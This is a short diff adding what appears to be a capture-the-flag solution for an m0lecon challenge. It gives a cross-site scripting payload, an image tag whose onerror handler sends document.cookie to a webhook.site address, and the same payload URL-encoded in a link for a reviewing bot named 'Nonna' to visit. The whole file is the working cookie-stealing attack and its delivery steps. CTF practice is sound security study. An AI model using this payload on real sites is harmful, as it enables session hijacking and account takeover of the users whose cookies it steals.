@@ -1,0 +1,8 @@
+
+# send the following command in the search box
+<img src="x" onerror="fetch('https://webhook.site/bbf723b9-91d1-45e6-a4af-c412b6abf170/?cookie='+document.cookie)">
+
+
+# let Nonna check this url which is the first one encoded
+https://f599dc0f-ad17-485d-97cf-48ee54d2c1b6.offsec.m0lecon.it/?q=%3Cimg+src%3D%22x%22+onerror%3D%22fetch%28%27https%3A%2F%2Fwebhook.site%2Fbbf723b9-91d1-45e6-a4af-c412b6abf170%2F%3Fcookie%3D%27%2Bdocument.cookie%29%22%3E
+
